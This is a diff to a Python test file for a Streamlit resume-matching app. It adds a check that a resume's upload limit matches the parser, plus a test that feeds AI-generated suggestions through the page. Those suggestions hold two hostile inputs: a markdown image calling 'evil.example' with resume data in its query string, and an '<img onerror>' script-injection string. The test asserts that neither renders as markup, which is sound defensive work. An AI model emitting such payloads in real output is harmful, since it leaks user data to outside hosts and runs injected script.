@@ -1,7 +1,10 @@
 """Runs the real Streamlit page, without a browser."""
 
+import tomllib
+
 from streamlit.testing.v1 import AppTest
 
+import parser
 from matcher import match_resume_to_jd
 
 
@@ -27,3 +30,23 @@ def test_results_show_the_weights_really_used(resume, job):
     assert not app.exception
     assert {m.label: m.value for m in app.metric}["Semantic"] == "n/a"
     assert any("67% skills + 33% keyword" in m.value for m in app.markdown)
+
+
+def test_ai_text_is_never_shown_as_markup(resume, job):
+    app = AppTest.from_file("../app.py", default_timeout=30)
+    text = resume("resume_software_engineer.docx").text
+    app.session_state["analyzed"] = True
+    app.session_state["match"] = match_resume_to_jd(text, job("jd_backend_engineer.txt"))
+    app.session_state["suggestions"] = [
+        "![x](https://evil.example/?q=resume)", "<img src=x onerror=alert(1)>"]
+    app.run()
+    assert not app.exception
+    assert not any("evil.example" in m.value for m in app.markdown)
+    shown = "".join(str(h.proto) for h in app.get("html"))
+    assert "&lt;img" in shown
+    assert "<img" not in shown
+
+
+def test_upload_limit_matches_the_parser():
+    with open(".streamlit/config.toml", "rb") as f:
+        assert tomllib.load(f)["server"]["maxUploadSize"] == parser.MAX_FILE_MB
